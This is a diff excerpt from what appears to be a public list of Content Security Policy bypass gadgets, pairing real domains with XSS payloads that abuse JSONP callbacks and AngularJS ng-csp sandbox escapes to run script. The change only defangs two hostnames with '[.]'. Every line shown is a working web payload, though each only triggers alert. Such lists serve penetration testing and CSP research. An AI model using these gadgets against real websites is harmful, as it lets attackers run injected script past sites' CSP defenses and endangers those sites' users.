@@ -171,7 +171,7 @@ iam.clients6.google.com	<script src="https://iam.clients6.google.com/v1/projects
 id.cxense.com	<script src=https://id.cxense.com/public/user/id?callback=alert></script>
 identitytoolkit.googleapis.com	<script src="https://identitytoolkit.googleapis.com/v1/projects?callback=alert(1)"></script>
 improvedigital.com	<script src="https://improvedigital.com/wp-json?_jsonp=window.alert"></script>
-ims-na1.adobelogin.com	<script src="https://ims-na1.adobelogin.com/ims/validate_token/v1?callback=alert"></script>
+ims-na1.adobelogin[.]com	<script src="https://ims-na1.adobelogin[.]com/ims/validate_token/v1?callback=alert"></script>
 info.cloudflare.com	<script src="https://info.cloudflare.com//index.php/form/getForm?munchkinId=194-VVC-221&form=1077&callback=alert"></script>
 info.elastic.co	<script src="https://info.elastic.co/index.php/form/getForm?munchkinId=813-MAM-392&form=6196&callback=alert"></script>
 inno.blob.core.windows.net	<body ng-app ng-csp><script src="https://inno.blob.core.windows.net/new/libs/AngularJS/1.2.1/angular.min.js"></script><div ng-app ng-csp><div ng-focus="x=$event;" id=f tabindex=0>foo</div><div ng-repeat="(key, value) in x.view"><div ng-if="key == 'window'">{{ [1].reduce(value.alert, 1); }}</div></div></div></body>
@@ -188,7 +188,7 @@ kampyle.com	<script src="https://kampyle.com/wp-json?_jsonp=window.alert"></scri
 kbcprod.service-now.com	<body ng-app ng-csp><script src="https://kbcprod.service-now.com/scripts/angular_includes_1.5.11.jsx"></script><input autofocus ng-focus="$event.composedPath()|orderBy:'[].constructor.from([1],alert)'"></body>
 kck3hlb9.dashlane.com	<script src="https://kck3hlb9.dashlane.com/1/installerlog/create?callback=window.alert"></script>
 kendo.cdn.telerik.com	<body ng-app ng-csp><script src="https://kendo.cdn.telerik.com/2015.2.805/js/angular.min.js"></script><input autofocus ng-focus="$event.composedPath()|orderBy:'[].constructor.from([1],alert)'"></body>
-lghnh-mkt-prod1.campaign.adobe.com	<script src="https://lghnh-mkt-prod1.campaign.adobe.com/lgh/at_seg_list.jssp?callback=alert(1)-"></script>
+lghnh-mkt-prod1.campaign.adobe[.]com	<script src="https://lghnh-mkt-prod1.campaign.adobe[.]com/lgh/at_seg_list.jssp?callback=alert(1)-"></script>
 libsyn.com	<script src="https://libsyn.com/wp-json?_jsonp=window.alert"></script>
 links.services.disqus.com	<script src="https://links.services.disqus.com/api/ping?format=jsonp&key=cfdfcf52dffd0a702a61bad27507376d&loc=http%3A%2F%2Fabcnews.go.com%2Fblogs%2Fhealth%2F2013%2F03%2F21%2F1-in-10-u-s-deaths-blamed-on-salt%2F&subId=2329827&v=1&jsonp=alert%281337%29"></script>
 locate.pricespider.com	<script src="https://locate.pricespider.com/?callback=alert(1)"></script>
